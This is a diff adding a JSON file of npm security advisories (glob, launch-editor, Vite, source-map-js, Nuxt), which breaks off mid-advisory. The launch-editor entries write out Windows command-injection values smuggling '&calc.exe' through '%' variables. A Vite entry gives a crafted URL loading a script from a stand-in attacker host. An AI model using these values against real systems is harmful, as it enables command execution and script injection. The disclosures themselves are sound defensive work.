@@ -1,0 +1,1923 @@
+{
+  "differences": [],
+  "ecosystems": ["npm"],
+  "recordedAt": "2026-11-17T12:30:18.967Z",
+  "records": [
+    {
+      "affected": [
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 14.0.1",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-3g3m-2fjr-6pw4/GHSA-3g3m-2fjr-6pw4.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "glob",
+            "purl": "pkg:npm/glob"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "9.0.0"
+                },
+                {
+                  "fixed": "14.0.2"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        }
+      ],
+      "aliases": ["CVE-2026-118773"],
+      "database_specific": {
+        "cwe_ids": ["CWE-400"],
+        "github_reviewed": true,
+        "github_reviewed_at": "2026-10-30T23:09:11Z",
+        "nvd_published_at": "2026-10-29T19:17:19Z",
+        "severity": "MODERATE"
+      },
+      "details": "### Summary\n\nIn glob 13.0.6, an aborted async walk rejects or emits an error but continues recursively reading directories in the background.\n\nThe root cause is that abort branches in src/walker.ts call cb() without returning. As a result, callers that rely on signal or AbortSignal.timeout() to bound glob traversal cost can still incur filesystem I/O and CPU work after the request has already been rejected.\n\n### Details\n\nThis was reproduced on glob v13.0.6 (commit e80cb38ae60d6cbff9e75f39032a994858994d35).\n\nThe README documents that the signal option cancels the glob walk. However, in src/walker.ts, the following methods call cb() when this.signal?.aborted is true but do not return:\n\n- GlobUtil.walkCB()\n- GlobUtil.walkCB2()\n- GlobUtil.walkCBSync()\n- GlobUtil.walkCB2Sync()\n\nExample vulnerable pattern:\n\nif (this.signal?.aborted) cb()\n\nBecause execution continues after cb(), the walker still reaches processor.processPatterns(), readdirCB(), and recursive walkCB2() calls.\n\nThe issue was directly demonstrated against v13.0.6. A source-history review shows the same missing-return pattern is present in tagged releases from v9.0.0 through v13.0.6.\n\nThe issue affects both glob() and globStream().\n\nRecommended fix:\nChange each abort branch to return immediately:\n\nif (this.signal?.aborted) return cb()\n\n### Proof of concept\n\nEnvironment:\n- Linux x86_64\n- Node.js v22.23.3\n- npm 10.9.9\n- glob 13.0.6\n\nReproduction steps:\n\n1. Install the affected package:\n   npm init -y\n   npm install glob@13.0.6\n\n2. Run the attached PoC:\n   node poc/abort-continues-work.mjs\n\nThe PoC aborts after the first readdir() call, waits briefly, and counts how many more directory reads happen after the promise has already rejected.\n\nObserved output on the vulnerable version:\n\n{\n  \"rejection\": \"Error: probe-abort\",\n  \"readdirCalls\": 1365,\n  \"readdirCallsAtReject\": 5,\n  \"readdirCallsAfterReject\": 1360\n}\n\nExpected behavior:\nreaddirCallsAfterReject should be 0.\n\nA second PoC using AbortSignal.timeout() also reproduces the issue:\n\n{\n  \"rejection\": \"TimeoutError: The operation was aborted due to timeout\",\n  \"readdirCalls\": 133,\n  \"readdirCallsAtReject\": 1,\n  \"readdirCallsAfterReject\": 132\n}\n\nThe same test against a patched build with return cb() in the four abort branches stops immediately:\n\n{\n  \"readdirCalls\": 1,\n  \"readdirCallsAtReject\": 1,\n  \"readdirCallsAfterReject\": 0\n}\n\n### Impact\n\nThis is an availability issue.\n\nApplications that expose globbing over attacker-influenced patterns or attacker-controlled directory trees and use AbortSignal / AbortSignal.timeout() as a traversal budget can still perform significant filesystem I/O and CPU work after a request has already timed out or been canceled.\n\nRepeated timed-out requests can stack background glob walks and degrade worker throughput or service availability.\n\nNo confidentiality or integrity impact was observed.",
+      "id": "GHSA-3g3m-2fjr-6pw4",
+      "modified": "2026-10-30T23:15:04.503965732Z",
+      "published": "2026-10-30T23:09:11Z",
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/isaacs/node-glob/security/advisories/GHSA-3g3m-2fjr-6pw4"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-118773"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/isaacs/node-glob/commit/4682e8c9babee1b385202ede36389634e12076d7"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/isaacs/node-glob"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/isaacs/node-glob/releases/tag/v14.0.2"
+        }
+      ],
+      "schema_version": "1.9.2",
+      "severity": [
+        {
+          "score": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:N/VI:N/VA:L/SC:N/SI:N/SA:N",
+          "type": "CVSS_V4"
+        }
+      ],
+      "summary": "Glob: AbortSignal cancellation bypass allows post-timeout filesystem traversal"
+    },
+    {
+      "affected": [
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 2.14.1",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-587h-7wmj-h5pm/GHSA-587h-7wmj-h5pm.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "launch-editor",
+            "purl": "pkg:npm/launch-editor"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "2.14.2"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 8.3.2",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-587h-7wmj-h5pm/GHSA-587h-7wmj-h5pm.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "8.3.0"
+                },
+                {
+                  "fixed": "8.3.3"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 8.2.3",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-587h-7wmj-h5pm/GHSA-587h-7wmj-h5pm.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "8.2.0"
+                },
+                {
+                  "fixed": "8.2.4"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 8.1.5",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-587h-7wmj-h5pm/GHSA-587h-7wmj-h5pm.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "8.0.0"
+                },
+                {
+                  "fixed": "8.1.6"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 7.3.6",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-587h-7wmj-h5pm/GHSA-587h-7wmj-h5pm.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "7.0.0"
+                },
+                {
+                  "fixed": "7.3.7"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 6.4.3",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-587h-7wmj-h5pm/GHSA-587h-7wmj-h5pm.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "6.4.4"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 1.0.0",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-587h-7wmj-h5pm/GHSA-587h-7wmj-h5pm.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite-plus",
+            "purl": "pkg:npm/vite-plus"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "1.1.0"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        }
+      ],
+      "aliases": ["CVE-2026-112942"],
+      "database_specific": {
+        "cwe_ids": ["CWE-77"],
+        "github_reviewed": true,
+        "github_reviewed_at": "2026-10-20T19:48:25Z",
+        "nvd_published_at": "2026-10-20T15:17:17Z",
+        "severity": "HIGH"
+      },
+      "details": "### Summary\n\n`launch-editor` checked `fs.existsSync(fileName)` before passing a supplied path to an editor command. On Windows, an attacker can bypass this check with a crafted path ending in `\\\\..:line:column`. This removes the requirement that the attacker be able to place a file with a malicious filename.\n\nCombined with the `%` escaping issue described in [GHSA-698v-4r3x-3vcv](https://github.com/vitejs/launch-editor/security/advisories/GHSA-698v-4r3x-3vcv), this bypass can lead to OS command injection when an attacker controls the file argument.\n\n### Impact\n\nOnly apps that runs on Windows is affected.\n\n### Details\n\nThe earlier advisory assumed that `fs.existsSync()` required an attacker-controlled filename to exist. This advisory covers a bypass of that requirement.\n\nA crafted value ending in `\\\\..:1:1` is interpreted differently by `launch-editor-middleware`, `launch-editor`, and Windows:\n\n1. `launch-editor-middleware` calls `path.resolve()` while the final path component is `..:1:1`, so it is not treated as a parent-directory component.\n2. `launch-editor` treats `:1:1` as a line-and-column suffix and removes it, leaving a path ending in `\\\\..`.\n3. On Windows, `fs.existsSync()` accepts the resulting path as the existing parent directory even though the attacker-controlled preceding component does not exist.\n4. Because the existence check passes, the crafted filename reaches the Windows shell command.",
+      "id": "GHSA-587h-7wmj-h5pm",
+      "modified": "2026-10-20T20:00:04.608979840Z",
+      "published": "2026-10-20T19:48:25Z",
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/vitejs/launch-editor/security/advisories/GHSA-587h-7wmj-h5pm"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-112942"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/vitejs/launch-editor/commit/f13cd835d4b8e860b1d4d080ad8a490cc2463679"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/vitejs/launch-editor"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/vitejs/launch-editor/releases/tag/v2.14.2"
+        }
+      ],
+      "schema_version": "1.9.0",
+      "severity": [
+        {
+          "score": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:A/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N",
+          "type": "CVSS_V4"
+        }
+      ],
+      "summary": "launch-editor: `fs.existsSync()` existence check can be bypassed on Windows"
+    },
+    {
+      "affected": [
+        {
+          "database_specific": {
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-68fv-2mgg-jv7q/GHSA-68fv-2mgg-jv7q.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "source-map-js",
+            "purl": "pkg:npm/source-map-js"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "1.0.0"
+                },
+                {
+                  "fixed": "1.2.2"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        }
+      ],
+      "aliases": ["CVE-2026-93749"],
+      "database_specific": {
+        "cwe_ids": ["CWE-1284"],
+        "github_reviewed": true,
+        "github_reviewed_at": "2026-10-05T23:31:22Z",
+        "nvd_published_at": "2026-09-18T18:18:33Z",
+        "severity": "HIGH"
+      },
+      "details": "source-map-js through 1.2.1 fails to validate the per-section offset line value in indexed source maps, allowing attackers to specify arbitrary numeric values. Attackers can supply extremely large offset line values that cause synchronous event loop blocking for extended periods, preventing the service from handling other requests.",
+      "id": "GHSA-68fv-2mgg-jv7q",
+      "modified": "2026-10-05T23:45:07.974936711Z",
+      "published": "2026-09-18T18:31:44Z",
+      "references": [
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-93749"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/7rulnik/source-map-js/issues/76"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/7rulnik/source-map-js/pull/79"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/7rulnik/source-map-js/commit/cf7658058ceeaa8619d5ae0ec90be6905209d016"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/7rulnik/source-map-js"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/7rulnik/source-map-js/blob/c1cd8904bb7bd0c7fb5879fcda48134d82a27934/lib/source-node.js#L115-L118"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/7rulnik/source-map-js/releases/tag/v1.2.2"
+        },
+        {
+          "type": "WEB",
+          "url": "https://www.vulncheck.com/advisories/source-map-js-through-1.2.1-event-loop-denial-of-service"
+        }
+      ],
+      "schema_version": "1.9.0",
+      "severity": [
+        {
+          "score": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+          "type": "CVSS_V3"
+        },
+        {
+          "score": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N",
+          "type": "CVSS_V4"
+        }
+      ],
+      "summary": "source-map-js allows event-loop denial of service through indexed source-map section offsets"
+    },
+    {
+      "affected": [
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 2.14.1",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-698v-4r3x-3vcv/GHSA-698v-4r3x-3vcv.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "launch-editor",
+            "purl": "pkg:npm/launch-editor"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "2.14.2"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 8.3.2",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-698v-4r3x-3vcv/GHSA-698v-4r3x-3vcv.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "8.3.0"
+                },
+                {
+                  "fixed": "8.3.3"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 8.2.3",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-698v-4r3x-3vcv/GHSA-698v-4r3x-3vcv.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "8.2.0"
+                },
+                {
+                  "fixed": "8.2.4"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 8.1.5",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-698v-4r3x-3vcv/GHSA-698v-4r3x-3vcv.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "8.0.0"
+                },
+                {
+                  "fixed": "8.1.6"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 7.3.6",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-698v-4r3x-3vcv/GHSA-698v-4r3x-3vcv.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "7.0.0"
+                },
+                {
+                  "fixed": "7.3.7"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 6.4.3",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-698v-4r3x-3vcv/GHSA-698v-4r3x-3vcv.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "6.4.4"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 1.0.0",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-698v-4r3x-3vcv/GHSA-698v-4r3x-3vcv.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite-plus",
+            "purl": "pkg:npm/vite-plus"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "1.1.0"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        }
+      ],
+      "aliases": ["CVE-2026-112943"],
+      "database_specific": {
+        "cwe_ids": ["CWE-78"],
+        "github_reviewed": true,
+        "github_reviewed_at": "2026-10-20T18:30:24Z",
+        "nvd_published_at": "2026-10-20T15:17:17Z",
+        "severity": "MODERATE"
+      },
+      "details": "### Summary\n\n`launch-editor` did not escape `%` on Windows when passing an argument to `cmd`. When an environment variable contained a malicious value, it was possible that that content to be executed.\n\n### Impact\n\nOnly apps that match all of the following conditions are affected:\n\n- The user uses Windows\n- An attacker can place a file with the malicious filename containing `&` or `%`\n- Either of\n  - An attacker can inject an environment variable with a malicious value\n  - An attacker can add a NTFS alternate data stream to the file placed\n\n### Details\n\nUnlike `.sh` files, `.bat` / `.cmd` files on Windows cannot be called directly using [`child_process.spawn`](https://nodejs.org/docs/latest-v24.x/api/child_process.html#child_processspawncommand-args-options) and requires passing them as an argument of `cmd.exe`. To do so, launch-editor escapes the arguments passed to `cmd.exe`. But `launch-editor` did not escape `%` which is used for environment variables.\n\nBecause `launch-editor` checks if the argument matches an existing filename, the attack requires the attacker to be able to place a file.\n\n- If the attacker can inject an environment variable as well, they can include the subcommand in the env variable (e.g. set ` &calc.exe ` to `%ENV%`) and call `launchEditor` with `something%ENV%`.\n- If the attacker can place a NTFS alternate data stream to the file (e.g. a NTFS alternate data stream named `~-38%calc.exe`), they can call `launchEditor` with `something %CMDCMDLINE:~-38%calc.exe`.\n- If the attacker can create a filename containing the `%CD%` and the subcommand (e.g. `&calc.exe `), they can call `launchEditor` with `./%CD%`",
+      "id": "GHSA-698v-4r3x-3vcv",
+      "modified": "2026-10-20T18:45:09.467993691Z",
+      "published": "2026-10-20T18:30:24Z",
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/vitejs/launch-editor/security/advisories/GHSA-698v-4r3x-3vcv"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-112943"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/vitejs/launch-editor/pull/155"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/vitejs/launch-editor/commit/3c2f9bf2ff8fe63d056a8f9cc52d825b66ca79fc"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/vitejs/launch-editor"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/vitejs/launch-editor/releases/tag/v2.14.2"
+        }
+      ],
+      "schema_version": "1.9.0",
+      "severity": [
+        {
+          "score": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:L/VI:L/VA:L/SC:N/SI:N/SA:N",
+          "type": "CVSS_V4"
+        }
+      ],
+      "summary": "launch-editor: escapeCmdArgs() omits % escaping on Windows"
+    },
+    {
+      "affected": [
+        {
+          "database_specific": {
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-96x6-fvhx-49hg/GHSA-96x6-fvhx-49hg.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "nuxt",
+            "purl": "pkg:npm/nuxt"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "4.0.0"
+                },
+                {
+                  "fixed": "4.6.4"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "< 4.0.0",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-96x6-fvhx-49hg/GHSA-96x6-fvhx-49hg.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "nuxt",
+            "purl": "pkg:npm/nuxt"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "3.0.0"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        }
+      ],
+      "aliases": ["CVE-2026-128075"],
+      "database_specific": {
+        "cwe_ids": ["CWE-209"],
+        "github_reviewed": true,
+        "github_reviewed_at": "2026-11-16T15:01:26Z",
+        "nvd_published_at": "2026-11-13T18:17:36Z",
+        "severity": "MODERATE"
+      },
+      "details": "### Summary\n\nWhen a page, plugin or route middleware throws an error that is not an HTTP error, Nuxt wraps it with `createError` before rendering the error page. The wrapped error was treated as one the app raised deliberately, so in production its `message` and `data` were sent to the client in the error page payload (`__NUXT_DATA__`) and in JSON error responses. For a failed `$fetch`, that is the URL that was requested (including its query string) and the body of the upstream error response.\n\n### Impact\n\nAn application is affected if server-rendered code lets an error with sensitive details reach the error page, for example:\n\n```vue\n<script setup lang=\"ts\">\nconst route = useRoute()\n// the upstream error body, and the token in the URL, reach the client if this request fails\nawait $fetch(`http://users.internal/users/${route.params.id}?token=${useRuntimeConfig().usersToken}`)\n</script>\n```\n\nAnyone who can make the request fail (for example by requesting an id the upstream service rejects) receives `[GET] \"http://users.internal/users/1?token=...\": 502` and the upstream response body. This happens regardless of what a custom `error.vue` renders, because the details are part of the payload. With the default configuration, the HTTP status line is not affected.\n\nThe same applies to any other error thrown during server rendering, such as a database driver error whose message names an internal host.\n\nErrors created deliberately with `createError` (or `showError`) are not affected: their `message` and `data` are meant for the client. Errors returned by `useFetch` and `useAsyncData` are also unchanged, as they are part of the payload by design. Server routes (`server/api`) are not affected.\n\n### Patches\n\nFixed in `nuxt@4.6.4`. Nuxt now marks any thrown value that is not already an HTTP error as `unhandled`, so the error page and JSON responses receive its status and a generic message. As a result, the error page no longer shows the message of an error thrown with `throw new Error(...)` in production; throw a `createError` with what the client may see instead.\n\nNuxt 3 has reached end of life and will not receive a fix. Upgrade to Nuxt 4, or apply the workaround below.\n\n### Workarounds\n\nCatch errors from server-side requests and rethrow them with only the details the client may see:\n\n```ts\ntry {\n  await $fetch(url)\n} catch (error) {\n  throw createError({ statusCode: 502, statusMessage: 'Upstream request failed' })\n}\n```\n\nAlternatively, add a Nitro plugin that hides the details of errors Nuxt wrapped. This also hides the details of a `createError` called with an `Error` (or with a `cause`):\n\n```ts\n// server/plugins/hide-error-details.ts\nexport default defineNitroPlugin((nitroApp) => {\n  nitroApp.hooks.hook('error', (error) => {\n    const cause = (error as { cause?: unknown }).cause\n    if (cause instanceof Error && !(cause.constructor as { __h3_error__?: boolean }).__h3_error__) {\n      Object.assign(error, { unhandled: true, data: undefined })\n    }\n  })\n})\n```\n\nIf secrets such as tokens in upstream URLs may have been exposed this way, rotate them.\n\n### Credits\n\nThanks to abhijit_dave for reporting this through the Vercel HackerOne program.",
+      "id": "GHSA-96x6-fvhx-49hg",
+      "modified": "2026-11-16T15:15:03.553381168Z",
+      "published": "2026-11-16T15:01:26Z",
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/nuxt/nuxt/security/advisories/GHSA-96x6-fvhx-49hg"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-128075"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/nuxt/nuxt/commit/8c56b71e4d0377c5c047799078db09c6b3d4fde5"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/nuxt/nuxt"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/nuxt/nuxt/releases/tag/v4.6.4"
+        }
+      ],
+      "schema_version": "1.9.2",
+      "severity": [
+        {
+          "score": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N",
+          "type": "CVSS_V3"
+        }
+      ],
+      "summary": "Nuxt exposes the message and data of unhandled errors thrown during server rendering"
+    },
+    {
+      "affected": [
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 8.3.2",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-9jrq-w75r-8gcw/GHSA-9jrq-w75r-8gcw.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "8.3.0"
+                },
+                {
+                  "fixed": "8.3.3"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 8.2.3",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-9jrq-w75r-8gcw/GHSA-9jrq-w75r-8gcw.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "8.2.0"
+                },
+                {
+                  "fixed": "8.2.4"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 8.1.5",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-9jrq-w75r-8gcw/GHSA-9jrq-w75r-8gcw.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "8.0.0"
+                },
+                {
+                  "fixed": "8.1.6"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 7.3.6",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-9jrq-w75r-8gcw/GHSA-9jrq-w75r-8gcw.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "7.0.0"
+                },
+                {
+                  "fixed": "7.3.7"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 6.4.3",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-9jrq-w75r-8gcw/GHSA-9jrq-w75r-8gcw.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "6.4.4"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 1.0.0",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-9jrq-w75r-8gcw/GHSA-9jrq-w75r-8gcw.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite-plus",
+            "purl": "pkg:npm/vite-plus"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "1.1.0"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        }
+      ],
+      "aliases": ["CVE-2026-112945"],
+      "database_specific": {
+        "cwe_ids": ["CWE-80"],
+        "github_reviewed": true,
+        "github_reviewed_at": "2026-10-21T16:48:14Z",
+        "nvd_published_at": "2026-10-20T16:17:05Z",
+        "severity": "LOW"
+      },
+      "details": "### Summary\n\nWhen accessing a malicious site while a dev server using Vite is running, that site was able to load scripts in a page served by the dev server.\n\n### Impact\n\nOnly apps that match the following conditions are affected:\n\n- the dev server passes an unchanged browser request URL to `server.transformIndexHtml`: this is normally used for `server.middlewareMode: true` or `appType: 'custom'`. The internal call for `appType: 'spa'` and `appType: 'mpa'` does not match this.\n- the transformed HTML contains an inline module script\n- from the script in the page served by the dev server, the app stores sensitive values in the location accessible or allows critical actions\n\n### Details\n\n[Vite's SSR guide for 8.2.1](https://github.com/vitejs/vite/blob/421615865dad3ed39137d17281814fc78a41246c/docs/guide/ssr.md#L119-L131) documents the affected setup. The application embeds Vite in middleware mode, reads trusted HTML, and passes the browser's unchanged request URL to the transform:\n\n```js\nconst url = req.originalUrl\ntemplate = await vite.transformIndexHtml(url, template)\n```\n\nFor a development server at `http://localhost:5173`, an attacker can send this URL:\n\n```text\nhttp://localhost:5173//evil.example/payload.js?/../../package.json\n```\n\nIn Vite 8.2.1, [`createDevHtmlTransformFn` and `getHtmlFilename` in `indexHtml.ts`](https://github.com/vitejs/vite/blob/421615865dad3ed39137d17281814fc78a41246c/packages/vite/src/node/server/middlewares/indexHtml.ts#L99-L115) use the request URL 